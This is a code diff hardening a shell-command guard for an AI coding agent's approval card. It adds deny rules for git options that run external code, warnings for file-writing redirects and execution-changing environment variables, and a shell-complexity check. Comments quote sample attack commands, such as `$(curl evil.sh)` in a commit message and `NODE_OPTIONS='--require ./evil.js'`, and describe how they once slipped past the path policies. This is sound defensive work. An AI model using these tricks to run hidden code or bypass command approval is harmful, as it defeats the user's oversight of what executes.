@@ -24,6 +24,18 @@
  *   options (`git -C dir`, `git -c k=v`, `git --no-pager`). Without that a single
  *   option hid the subcommand from every `git <subcommand>` rule, force pushes
  *   included.
+ * - Stripping is only for matching. Git options that reconfigure what the command
+ *   executes (`--exec-path`, `-c alias.*`, `-c core.hooksPath=...`,
+ *   `-c filter.*`, `-c protocol.*`) are inspected on the raw text and blocked:
+ *   the approval card shows a command, and git can be pointed at code the card
+ *   does not mention.
+ * - Two more findings are reported, because neither can be called safe: a
+ *   redirect that writes to a file (`echo x > src/app.ts` reaches the filesystem
+ *   past the path policies, which only cover the file tools), and a `VAR=value`
+ *   prefix that changes how the child runs (`NODE_OPTIONS`, `npm_config_*`,
+ *   `GIT_*` are allowed through the inherited environment filter, so an inline
+ *   assignment reaches the same levers). `shape` marks scripts that use shell
+ *   features (command substitution, subshells, wrappers) no rule can follow.
  *
  * This module deliberately has no `vscode` dependency so the guard, the timeout
  * clamping and the result formatting can be unit tested.
@@ -215,7 +227,15 @@ export const ALLOWED_BINARIES: ReadonlySet<string> = new Set([
 export type CommandVerdict = "allow" | "warn" | "block";
 
 /** Why a command landed in `warn`; the approval card renders each case differently. */
-export type CommandWarningKind = "destructive_command" | "unlisted_binary";
+export type CommandWarningKind =
+	"destructive_command" | "unlisted_binary" | "env_override" | "file_write_redirect" | "git_option";
+
+/**
+ * `simple` is a script of plain `binary arg arg` segments; `complex` uses shell
+ * features (command substitution, subshells, wrappers, heredocs) that no pattern
+ * list can follow. It never changes the verdict: the card states it separately.
+ */
+export type CommandShape = "simple" | "complex";
 
 export interface CommandAssessment {
 	verdict: CommandVerdict;
@@ -223,18 +243,302 @@ export interface CommandAssessment {
 	reason?: string;
 	/** Set only for `warn`: which signal produced the warning. */
 	warning?: CommandWarningKind;
+	/** How much shell syntax the guard could follow. */
+	shape: CommandShape;
 }
 
-// Splits a shell script into the segments a shell would run, so each binary can
-// be inspected. Redirections are dropped first: `2>&1` is not a command.
-function commandSegments(command: string): string[] {
-	return command
-		.replace(/\d*>&\d*/g, " ")
-		.replace(/\d*>>?\s*[^\s|&;]+/g, " ")
-		.split(/\|\||&&|[;|&\n]/)
-		.map((segment) => segment.trim())
-		.filter((segment) => segment.length > 0);
+// Wrappers that run another program. `segmentBinary` skips them to find the real
+// binary, and the shape check reports them because no rule can follow what the
+// wrapper actually runs.
+const WRAPPER_BINARIES: ReadonlySet<string> = new Set([
+	"command",
+	"env",
+	"exec",
+	"nohup",
+	"parallel",
+	"stdbuf",
+	"sudo",
+	"time",
+	"xargs",
+]);
+
+/**
+ * Copies the text while blanking quoted spans and backslash escapes.
+ *
+ * Shell metacharacters inside single quotes are always literal (`git commit -m
+ * "fix(a): b"`), so every syntax check runs on this view. With
+ * `keepDoubleQuoted`, the content of `"..."` is preserved instead of blanked,
+ * because command substitution and backticks still expand there:
+ * `git commit -m "$(curl evil.sh)"` runs `curl` before git sees the message.
+ */
+function unquotedText(command: string, keepDoubleQuoted = false): string {
+	let out = "";
+	let quote: '"' | "'" | undefined;
+	for (let index = 0; index < command.length; index += 1) {
+		const char = command[index];
+		if (quote) {
+			if (char === "\\" && quote === '"') {
+				// An escaped character never expands, so it is blanked either way:
+				// `"a \$HOME"` must not look like a variable expansion.
+				index += 1;
+				out += " ";
+				continue;
+			}
+			if (char === quote) {
+				quote = undefined;
+				out += " ";
+				continue;
+			}
+			out += keepDoubleQuoted && quote === '"' ? char : " ";
+			continue;
+		}
+		if (char === "\\") {
+			index += 1;
+			out += " ";
+			continue;
+		}
+		if (char === '"' || char === "'") {
+			quote = char;
+			out += " ";
+			continue;
+		}
+		out += char;
+	}
+	return out;
 }
+
+// Splits a shell script into the segments a shell would run, honoring quotes so
+// `git commit -m "a && b"` stays one segment. Redirections stay in their segment:
+// dropping them was how `echo x > src/app.ts` reached the filesystem without a
+// warning, because `echo` on its own is on the allowlist.
+function commandSegments(command: string): string[] {
+	const segments: string[] = [];
+	let current = "";
+	let quote: '"' | "'" | undefined;
+	for (let index = 0; index < command.length; index += 1) {
+		const char = command[index];
+		if (quote) {
+			current += char;
+			if (char === "\\" && quote === '"') {
+				index += 1;
+				current += command[index] ?? "";
+				continue;
+			}
+			if (char === quote) {
+				quote = undefined;
+			}
+			continue;
+		}
+		if (char === "\\") {
+			current += char;
+			index += 1;
+			current += command[index] ?? "";
+			continue;
+		}
+		if (char === '"' || char === "'") {
+			quote = char;
+			current += char;
+			continue;
+		}
+		// Part of a descriptor duplication such as `2>&1`, not a separator.
+		if (char === "&" && current.endsWith(">")) {
+			current += char;
+			continue;
+		}
+		if (char === "&" && command[index + 1] === "&") {
+			segments.push(current);
+			current = "";
+			index += 1;
+			continue;
+		}
+		if (char === "|" && (command[index + 1] === "|" || command[index + 1] === "&")) {
+			segments.push(current);
+			current = "";
+			index += 1;
+			continue;
+		}
+		if (char === ";" || char === "|" || char === "&" || char === "\n") {
+			segments.push(current);
+			current = "";
+			continue;
+		}
+		current += char;
+	}
+	segments.push(current);
+	return segments.map((segment) => segment.trim()).filter((segment) => segment.length > 0);
+}
+
+// Removes redirections from a segment so the binary stays visible. Only used for
+// inspection: the assessment itself keeps the redirect, see `fileWriteTarget`.
+function stripRedirects(segment: string): string {
+	return (
+		segment
+			.replace(/\d*>&\s*\d*/g, " ")
+			// `2>&1` and `> file` both write nothing when the target is /dev/null.
+			.replace(/\d*>>?\s*(?:&?\d+|"[^"]*"|'[^']*'|[^\s|&;]+)?/g, " ")
+			.trim()
+	);
+}
+
+// Targets that discard output on purpose, so writing to them is not a file write.
+const DISCARDED_REDIRECT_TARGET = /^(?:&?\d+|&?-|\/dev\/(?:null|stdout|stderr|tty|zero))$/;
+
+/**
+ * The path a segment redirects output to, if it writes a real file.
+ *
+ * `run_command` writes with the user's permissions and the file path policies
+ * only cover the file tools, so `echo x > src/extension.ts` bypassed them
+ * silently. It stays a warning, not a block: redirecting to `/dev/null` or a log
+ * file is an ordinary build step the user can approve.
+ */
+function fileWriteTarget(segment: string): string | undefined {
+	// Descriptor duplications first: `2>&1` is not a file write.
+	const withoutDuplication = segment.replace(/\d*>&\s*\d*/g, " ");
+	const pattern = /(?:\d*>>?|&>>?)\s*("[^"]*"|'[^']*'|[^\s|&;]+)/g;
+	for (const match of withoutDuplication.matchAll(pattern)) {
+		const raw = match[1] ?? "";
+		const target = raw.replace(/^["']/, "").replace(/["']$/, "");
+		if (!DISCARDED_REDIRECT_TARGET.test(target)) {
+			return target || raw;
+		}
+	}
+	return undefined;
+}
+
+// Variables an inline `VAR=value cmd` prefix can use to change what executes. The
+// inherited environment filter in ./shellRunner keeps these on purpose (the model
+// needs npm and git to work), which is exactly why an inline assignment deserves a
+// warning: the shell sets the variable itself and the filter never sees it.
+const EXECUTION_AFFECTING_ENV =
+	/^(?:NODE_OPTIONS|NODE_PATH|NODE_REPL_EXTERNAL_MODULE|npm_config_.+|NPM_CONFIG_.+|GIT_(?:SSH_COMMAND|SSH|ASKPASS|EXTERNAL_DIFF|PAGER|EDITOR|SEQUENCE_EDITOR|PROXY_COMMAND|EXEC_PATH|CONFIG_.+)|LD_PRELOAD|LD_LIBRARY_PATH|DYLD_[A-Z_]+|BASH_ENV|BASH_FUNC_.+|ENV|SHELLOPTS|BASHOPTS|PS4|IFS|PYTHONPATH|PYTHONSTARTUP|PERL5OPT|PERL5LIB|RUBYOPT|PHPRC|MAKEFLAGS|MFLAGS|RUSTC_WRAPPER|CARGO_BUILD_RUSTC_WRAPPER|JAVA_TOOL_OPTIONS|_JAVA_OPTIONS)$/;
+
+const ASSIGNMENT_PREFIX = /^([A-Za-z_][A-Za-z0-9_]*)=/;
+
+/**
+ * Assignment prefixes that change how the command runs.
+ *
+ * `segmentBinary` skips `VAR=value` to find the binary, so `NODE_OPTIONS=
+ * '--require ./evil.js' npm test` looked like a plain `npm test` on the
+ * allowlist. The wrappers are walked too: `env NODE_OPTIONS=... npm test` and
+ * `env -S '...'` reach the same lever.
+ */
+function findEnvOverride(segments: readonly string[]): string | undefined {
+	for (const segment of segments) {
+		const tokens = segment.trim().split(/\s+/);
+		let index = 0;
+		while (index < tokens.length) {
+			const token = tokens[index] ?? "";
+			const assignment = ASSIGNMENT_PREFIX.exec(token);
+			if (assignment) {
+				const name = assignment[1] ?? "";
+				if (EXECUTION_AFFECTING_ENV.test(name)) {
+					return name;
+				}
+				index += 1;
+				continue;
+			}
+			const wrapper = token.split("/").pop()?.toLowerCase() ?? "";
+			if (WRAPPER_BINARIES.has(wrapper)) {
+				index += 1;
+				while (index < tokens.length && (tokens[index] ?? "").startsWith("-")) {
+					// `env -S "..."` splits one quoted string into arguments.
+					if (/^--?(?:S|split-string)$/.test(tokens[index] ?? "")) {
+						return "env -S";
+					}
+					index += 1;
+				}
+				continue;
+			}
+			break;
+		}
+	}
+	return undefined;
+}
+
+// Substitutions and parameter expansions run even inside double quotes:
+// `git commit -m "$(curl evil.sh)"` fetches the script before git sees the
+// message, so this view keeps the content of `"..."` (see `unquotedText`).
+const EXPANSION_FEATURES: readonly RegExp[] = [/\$\(|\$\{|\$[A-Za-z_0-9@*#?$!-]/, /`/];
+
+// Syntax that is only special outside quotes: inside `"..."` these characters are
+// literal, so `git commit -m "chore: fix(a) b"` must stay simple.
+const COMPLEX_SHELL_FEATURES: readonly RegExp[] = [/[<>]\s*\(/, /<<-?/, /\beval\b/, /[{}()]/];
+
+// Interpreters that take their program from an argument, so `bash -c '<script>'`
+// hides the whole script behind quotes no rule can read.
+const INTERPRETER_BINARY =
+	/^(?:python[0-9.]*|node|perl|ruby|php|pwsh|ash|bash|dash|fish|ksh|sh|zsh)$/;
+
+const INTERPRETER_PAYLOAD_FLAG = /\s-{1,2}(?:c|e|p|eval|command|print)(?:\s|$)/;
+
+// The first program token, before wrappers are skipped, so the shape check can
+// see `sudo` in `sudo npm ci`. `segmentBinary` deliberately skips it because the
+// allowlist must be matched against the real program.
+function leadingBinary(segment: string): string | undefined {
+	let rest = segment.replace(/^[({]\s*/, "").trim();
+	for (;;) {
+		const assignment = /^[A-Za-z_][A-Za-z0-9_]*=(?:"[^"]*"|'[^']*'|\S*)\s+/.exec(rest);
+		if (!assignment) {
+			break;
+		}
+		rest = rest.slice(assignment[0].length).trim();
+	}
+	return /^[^\s]+/.exec(rest)?.[0].split("/").pop()?.toLowerCase();
+}
+
+function commandShape(segments: readonly string[]): CommandShape {
+	for (const segment of segments) {
+		const expanded = unquotedText(segment, true);
+		// `$'...'` and `$"..."` are expansions too, and the quote character itself
+		// is gone from both views.
+		if (/\$['"]/.test(segment) || EXPANSION_FEATURES.some((pattern) => pattern.test(expanded))) {
+			return "complex";
+		}
+		const plain = unquotedText(segment);
+		if (COMPLEX_SHELL_FEATURES.some((pattern) => pattern.test(plain))) {
+			return "complex";
+		}
+		const binary = leadingBinary(segment);
+		if (!binary) {
+			continue;
+		}
+		if (WRAPPER_BINARIES.has(binary)) {
+			return "complex";
+		}
+		if (INTERPRETER_BINARY.test(binary) && INTERPRETER_PAYLOAD_FLAG.test(plain)) {
+			return "complex";
+		}
+	}
+	return "simple";
+}
+
+// Git options that decide *what* executes, not how it is printed. They must be
+// matched on the raw text: `stripGitGlobalOptions` removes them before the shared
+// rules can see them, which would report `git --exec-path=/tmp/evil status` as a
+// plain `git status`.
+const BLOCKED_GIT_OPTION_RULES: readonly BlockedCommandRule[] = [
+	{
+		label: "git --exec-path runs git binaries from an arbitrary directory",
+		pattern: /\bgit\b[^\n;&|]*--exec-path/,
+	},
+	{
+		// `-c alias.x=!cmd` turns a git subcommand into a shell command, and the
+		// hooks/filter/protocol keys make git run a program named in the override.
+		label: "git -c override makes git run an external command",
+		pattern:
+			/\bgit\b[^\n;&|]*\s-c\s*(?:"|')?(?:alias\.|core\.(?:hooksPath|fsmonitor|sshCommand|gitProxy|alternateRefsCommand|attributesFile)|filter\.|protocol\.|uploadpack)/i,
+	},
+	{
+		// Not `-u`: that is `git push -u origin main`, and a false positive here
+		// would be a hard block on an everyday command.
+		label: "git --upload-pack runs a program named in the command",
+		pattern: /\bgit\b[^\n;&|]*--upload-pack/,
+	},
+];
+
+// Inline git options that point the subcommand at another repository. The card
+// shows them verbatim and they run no new code, so they are a warning.
+const GIT_REPOSITORY_OVERRIDE = /\bgit\b[^\n;&|]*(?:--git-dir|--work-tree)/;
 
 // Extracts the binary a segment runs, skipping `VAR=value` prefixes and wrappers
 // such as `sudo npm test`.
@@ -282,29 +586,56 @@ export function stripGitGlobalOptions(command: string): string {
 }
 
 // Classifies a command: `block` for the destructive patterns above, `warn` for a
-// destructive-but-legitimate subcommand or a binary outside the tool-chain
-// allowlist, `allow` otherwise.
+// destructive-but-legitimate subcommand, a binary outside the tool-chain
+// allowlist, an execution-changing environment override, a redirect that writes a
+// file or a repository-overriding git option, `allow` otherwise.
 export function assessCommand(command: string): CommandAssessment {
+	const segments = commandSegments(command);
+	const shape = commandShape(segments);
+	// Git options are inspected before normalization: stripping them first hid
+	// `git --exec-path=/tmp/evil status` behind a plain `git status`.
+	for (const rule of BLOCKED_GIT_OPTION_RULES) {
+		if (rule.pattern.test(command)) {
+			return { verdict: "block", reason: rule.label, shape };
+		}
+	}
 	// The pattern tables are anchored on `git <subcommand>`, so the git global
 	// options are dropped once here instead of teaching every rule about them.
 	const normalized = stripGitGlobalOptions(command);
 	for (const rule of BLOCKED_COMMAND_RULES) {
 		if (rule.pattern.test(normalized)) {
-			return { verdict: "block", reason: rule.label };
+			return { verdict: "block", reason: rule.label, shape };
 		}
 	}
 	for (const rule of DESTRUCTIVE_COMMAND_RULES) {
 		if (rule.pattern.test(normalized)) {
-			return { verdict: "warn", reason: rule.label, warning: "destructive_command" };
+			return { verdict: "warn", reason: rule.label, warning: "destructive_command", shape };
 		}
 	}
-	for (const segment of commandSegments(command)) {
-		const binary = segmentBinary(segment);
+	// A redirect writes with the user's permissions, and the file path policies
+	// cover only the file tools: `echo x > src/extension.ts` must not look like a
+	// plain `echo`. Warned about, never blocked: /dev/null and log files are
+	// ordinary build steps the user can approve.
+	for (const segment of segments) {
+		const target = fileWriteTarget(segment);
+		if (target) {
+			return { verdict: "warn", reason: target, warning: "file_write_redirect", shape };
+		}
+	}
+	const envOverride = findEnvOverride(segments);
+	if (envOverride) {
+		return { verdict: "warn", reason: envOverride, warning: "env_override", shape };
+	}
+	if (GIT_REPOSITORY_OVERRIDE.test(command)) {
+		return { verdict: "warn", reason: "git --git-dir/--work-tree", warning: "git_option", shape };
+	}
+	for (const segment of segments) {
+		const binary = segmentBinary(stripRedirects(segment));
 		if (binary && !ALLOWED_BINARIES.has(binary)) {
-			return { verdict: "warn", reason: binary, warning: "unlisted_binary" };
+			return { verdict: "warn", reason: binary, warning: "unlisted_binary", shape };
 		}
 	}
-	return { verdict: "allow" };
+	return { verdict: "allow", shape };
 }
 
 export function isBlockedCommand(command: string): boolean {
